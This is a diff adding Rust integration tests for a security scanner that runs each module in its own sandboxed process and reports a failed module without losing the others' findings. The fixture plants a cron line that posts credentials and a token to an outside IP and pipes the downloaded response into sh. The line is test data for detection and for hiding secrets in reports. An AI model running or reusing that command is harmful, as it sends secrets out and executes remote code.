@@ -1,0 +1,161 @@
+//! Each module runs in a process of its own (the scanner itself, started again), with a memory and a
+//! time limit, and a limit on what it may send back. A module whose process dies takes only its own
+//! checks with it: the report keeps the other modules' findings, says that it is incomplete and which
+//! module is missing, and no baseline is saved from it. Everything else is the same as when the
+//! modules ran in the scanner's own process: hidden secrets, linked findings, notes and the inventory.
+//!
+//! A program of its own: it starts the scanner that cargo built for the tests.
+
+use scanner::config::Config;
+use scanner::report::Report;
+use scanner::scan::{no_baseline_after_failed_steps, Stall, NOT_CHECKED};
+use scanner::{run_scan, ModuleId, ScanOptions, SysRoot};
+use std::path::{Path, PathBuf};
+use std::time::Duration;
+
+fn scanner_program() -> PathBuf {
+    PathBuf::from(env!("CARGO_BIN_EXE_scanner"))
+}
+
+/// The self-test's made-up system, with secrets in a start file and in a command line.
+fn fixture() -> tempfile::TempDir {
+    let dir = tempfile::tempdir().expect("tempdir");
+    scanner::sandbox::build_fixture(dir.path()).expect("fixture");
+    let root = dir.path();
+    std::fs::create_dir_all(root.join("etc/cron.d")).expect("mkdir");
+    std::fs::write(
+        root.join("etc/cron.d/backup"),
+        "*/5 * * * * root curl -u admin:Hunter2Secret --data token=AbCdEf123456 http://198.51.100.7/x | sh\n",
+    )
+    .expect("cron");
+    // the system's mount table: without one, each process that reads it says it could not (a scan in
+    // one process reads it again only after a second, so its modules would say so less often)
+    std::fs::create_dir_all(root.join("proc/self")).expect("mkdir");
+    std::fs::write(root.join("proc/self/mountinfo"), "22 1 8:1 / / rw,relatime shared:1 - ext4 /dev/sda1 rw\n")
+        .expect("mountinfo");
+    dir
+}
+
+fn scan(root: &Path, opts: &ScanOptions) -> Report {
+    run_scan(&SysRoot::new(root), &Config::default(), opts, &|_| {})
+}
+
+fn in_processes() -> ScanOptions {
+    ScanOptions { module_program: Some(scanner_program()), ..ScanOptions::default() }
+}
+
+fn in_this_process() -> ScanOptions {
+    ScanOptions { module_program: None, ..ScanOptions::default() }
+}
+
+/// The report as JSON, without what differs from one run to the next (times, durations).
+fn comparable(report: &Report) -> serde_json::Value {
+    let mut value = serde_json::to_value(report).expect("json");
+    let object = value.as_object_mut().expect("object");
+    for key in ["generated_at", "duration_ms", "processes_read_at"] {
+        object.remove(key);
+    }
+    if let Some(modules) = object.get_mut("module_status").and_then(|m| m.as_array_mut()) {
+        for module in modules {
+            module.as_object_mut().expect("status").remove("duration_ms");
+        }
+    }
+    value
+}
+
+#[test]
+fn a_scan_in_a_process_per_module_reports_what_a_scan_in_one_process_does() {
+    let dir = fixture();
+    let one = scan(dir.path(), &in_this_process());
+    let many = scan(dir.path(), &in_processes());
+    assert!(one.findings.len() > 10, "the fixture gives findings: {}", one.findings.len());
+    assert_eq!(comparable(&many), comparable(&one));
+    // the secrets are hidden as before
+    let text = serde_json::to_string(&many).expect("json");
+    for secret in ["Hunter2Secret", "AbCdEf123456"] {
+        assert!(!text.contains(secret), "{secret} is in the report");
+    }
+    assert!(many.findings.iter().any(|f| f.evidence.contains("<hidden>")), "a hidden value is shown as hidden");
+    // findings of several modules are linked as before
+    assert_eq!(
+        many.findings.iter().filter(|f| f.part_of.is_some()).count(),
+        one.findings.iter().filter(|f| f.part_of.is_some()).count()
+    );
+    assert!(many.incomplete().is_none(), "{:?}", many.incomplete());
+}
+
+/// Runs `stall` in place of `module`, in its own process, and checks that only that module is
+/// missing.
+fn only_this_module_is_lost(stall: Stall, adjust: impl Fn(&mut ScanOptions), outcome: &str, why: &str) {
+    let lost = ModuleId::Updates;
+    let dir = fixture();
+    let mut opts = in_processes();
+    opts.time.test_stalls = vec![(lost, stall)];
+    adjust(&mut opts);
+    let report = scan(dir.path(), &opts);
+    let others = scan(
+        dir.path(),
+        &ScanOptions { modules: ModuleId::ALL.iter().copied().filter(|m| *m != lost).collect(), ..in_processes() },
+    );
+    // the other modules' findings are all there
+    let titles = |r: &Report| {
+        let mut t: Vec<String> =
+            r.findings.iter().filter(|f| f.module != lost.id()).map(|f| format!("{} {}", f.rule, f.title)).collect();
+        t.sort();
+        t
+    };
+    assert_eq!(titles(&report), titles(&others), "{stall:?}");
+    assert!(!report.findings.is_empty());
+    // the report says it is incomplete, and which module is missing
+    let status = report.module_status.iter().find(|s| s.module == lost.id()).expect("status of the lost module");
+    assert_eq!(status.outcome, outcome, "{stall:?}: {status:?}");
+    assert!(status.gaps.iter().any(|g| g.contains(why)), "{stall:?}: {:?}", status.gaps);
+    let incomplete = report.incomplete().unwrap_or_default();
+    assert!(incomplete.contains(lost.id()), "{stall:?}: {incomplete}");
+    assert!(report.notes.iter().any(|n| n.starts_with(lost.id()) && n.contains(why)), "{stall:?}: {:?}", report.notes);
+    assert!(!report.modules.iter().any(|m| m == lost.id()));
+    // and no baseline is made from it
+    let held = no_baseline_after_failed_steps(&report).unwrap_or_default();
+    assert!(held.contains(lost.id()), "{stall:?}: {held}");
+}
+
+#[test]
+fn a_module_whose_process_crashes_is_the_only_one_missing() {
+    only_this_module_is_lost(Stall::Abort, |_| {}, "failed", "its process ended without a result");
+}
+
+#[test]
+fn a_module_that_uses_more_than_its_memory_is_the_only_one_missing() {
+    only_this_module_is_lost(
+        Stall::Memory,
+        |opts| opts.time.test_module_memory = Some(256 << 20),
+        "failed",
+        "its process ended without a result",
+    );
+}
+
+#[test]
+fn a_module_that_sends_back_too_much_is_the_only_one_missing() {
+    only_this_module_is_lost(
+        Stall::Flood,
+        |opts| opts.time.test_module_output = Some(1 << 20),
+        "failed",
+        "sent back more than 1 MiB",
+    );
+}
+
+#[test]
+fn a_module_that_never_ends_is_stopped_at_its_time_limit_and_the_scan_goes_on() {
+    only_this_module_is_lost(
+        Stall::Never,
+        |opts| opts.time.test_times = Some((Duration::from_secs(3), Duration::from_secs(2))),
+        NOT_CHECKED,
+        "did not end within its time limit",
+    );
+}
+
+#[test]
+fn without_a_module_program_the_modules_run_in_the_scanners_own_process() {
+    // the library's default: a program that uses it says which program runs the modules
+    assert_eq!(ScanOptions::default().module_program, None);
+}
